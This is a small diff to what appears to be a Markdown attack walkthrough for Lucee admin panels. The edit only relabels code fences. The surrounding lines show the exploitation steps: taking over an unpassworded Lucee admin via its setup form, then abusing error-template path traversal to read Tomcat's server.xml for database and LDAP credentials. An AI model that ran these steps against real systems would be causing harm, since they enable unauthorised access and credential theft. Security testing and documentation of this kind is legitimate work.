@@ -56,7 +56,7 @@ curl https://target.example.com/cfapps/
 
 ## Stage 2 — Unauthenticated Lucee Admin Access
 
-```
+```text
 # Browse to Lucee admin — if no password set, setup form shown
 https://origin.target.example.com/lucee/lucee/admin/server.cfm
 # Set password (e.g. admin321)
@@ -81,7 +81,7 @@ lucee_new_password=admin321&lucee_new_password2=admin321&submit=save
 
 ## Stage 3 — Error Template Path Traversal (LFI)
 
-```
+```text
 # Navigate to error-mapping settings
 https://origin.target.example.com/lucee/lucee/admin/web.cfm?action=server.error
 
@@ -109,7 +109,7 @@ curl -sk -X GET \
 
 **Escalate to credentials:**
 
-```
+```text
 # Change template to:
 ../../../../../../../../usr/share/tomcat/conf/server.xml
 # Trigger 500 → server.xml with DB connection strings, LDAP bind creds
